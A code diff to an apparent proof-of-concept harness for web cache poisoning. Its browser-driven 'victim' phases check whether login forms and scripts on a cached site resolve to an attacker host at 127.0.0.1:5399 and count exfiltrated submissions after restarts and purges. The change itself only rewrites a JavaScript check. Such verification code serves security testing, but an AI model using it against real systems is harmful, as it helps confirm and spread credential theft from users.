@@ -319,7 +319,7 @@ def webkit_victim(edge_url, user, password, wait_s=30):
             page.goto(edge_url + "/", timeout=30000)
             result["page_url"] = page.url
             result["script_src"] = page.evaluate(
-                "() => { const s=document.querySelectorAll('script[src]'); for (const e of s) { if (e.src.indexOf('5399')>=0) return e.src; } return null; }")
+                "var s=document.querySelectorAll('script[src]'); for (var i=0;i<s.length;i++){ if (s[i].src.indexOf('5399')>=0) return s[i].src; } return null;")
             page.wait_for_timeout(4000)
             result["ok"] = True
         except Exception as e:
@@ -535,7 +535,7 @@ def variant_browser_arm(edge, variant, insecure=False, user="victim"):
         out["form_action_attr"] = js(driver, "return document.getElementById('loginForm').getAttribute('action')")
         out["form_action_prop"] = js(driver, "return document.getElementById('loginForm').action")
         out["login_page_script_src_prop"] = js(
-            driver, "() => { const s=document.querySelectorAll('script[src]'); for (const e of s) { if (e.src.indexOf('5399')>=0) return e.src; } return null; }")
+            driver, "var s=document.querySelectorAll('script[src]'); for (var i=0;i<s.length;i++){ if (s[i].src.indexOf('5399')>=0) return s[i].src; } return null;")
         form_to_attacker = "127.0.0.1:5399" in (out.get("form_action_prop") or "")
         out["form_resolved_to_attacker"] = form_to_attacker
         if form_to_attacker:
@@ -560,7 +560,7 @@ def variant_browser_arm(edge, variant, insecure=False, user="victim"):
         # (b) Url.Content sinks on the landing page
         driver.get(edge + "/")
         out["landing_script_src_prop"] = js(
-            driver, "() => { const s=document.querySelectorAll('script[src]'); for (const e of s) { if (e.src.indexOf('5399')>=0) return e.src; } return null; }")
+            driver, "var s=document.querySelectorAll('script[src]'); for (var i=0;i<s.length;i++){ if (s[i].src.indexOf('5399')>=0) return s[i].src; } return null;")
         out["landing_img_src_prop"] = js(driver, "return (document.getElementById('logo')||{}).src||null")
         out["landing_iframe_src_prop"] = js(driver, "return (document.getElementById('supportFrame')||{}).src||null")
         out["landing_legacy_form_action_prop"] = js(driver, "return (document.getElementById('legacyForm')||{}).action||null")
@@ -802,7 +802,7 @@ def phase_fleet():
         try:
             driver.get(EDGE_CACHE + "/")
             r["url"] = driver.current_url
-            r["script_src"] = js(driver, "() => { const s=document.querySelectorAll('script[src]'); for (const e of s) { if (e.src.indexOf('5399')>=0) return e.src; } return null; }")
+            r["script_src"] = js(driver, "var s=document.querySelectorAll('script[src]'); for (var i=0;i<s.length;i++){ if (s[i].src.indexOf('5399')>=0) return s[i].src; } return null;")
             r["img_src"] = js(driver, "return (document.getElementById('logo')||{}).src||null")
             r["iframe_src"] = js(driver, "return (document.getElementById('supportFrame')||{}).src||null")
             r["ok"] = True
@@ -1018,7 +1018,7 @@ def phase_post_restart():
         logged = login_any(driver, EDGE_CACHE, "victim")
         log("POST_RESTART_VICTIM_LOGIN", "yes" if logged else "no")
         driver.get(EDGE_CACHE + "/")
-        src = js(driver, "() => { const s=document.querySelectorAll('script[src]'); for (const e of s) { if (e.src.indexOf('5399')>=0) return e.src; } return null; }")
+        src = js(driver, "var s=document.querySelectorAll('script[src]'); for (var i=0;i<s.length;i++){ if (s[i].src.indexOf('5399')>=0) return s[i].src; } return null;")
         e = None
         deadline = time.time() + 45
         while time.time() < deadline:
@@ -1092,7 +1092,7 @@ def phase_post_purge():
         log("POST_RESTART_VICTIM_LOGIN", "yes" if logged else "no")
         driver.get(EDGE_CACHE + "/")
         time.sleep(3)
-        script_src = js(driver, "() => { const s=document.querySelectorAll('script[src]'); for (const e of s) { if (e.src.indexOf('5399')>=0) return e.src; } return null; }")
+        script_src = js(driver, "var s=document.querySelectorAll('script[src]'); for (var i=0;i<s.length;i++){ if (s[i].src.indexOf('5399')>=0) return s[i].src; } return null;")
         after = attacker_summary()
         delta = len(after.get("exfils") or []) - before
         log_json("POST_PURGE_FLEET_NEGATIVE", {"script_src": script_src, "exfil_delta": delta})
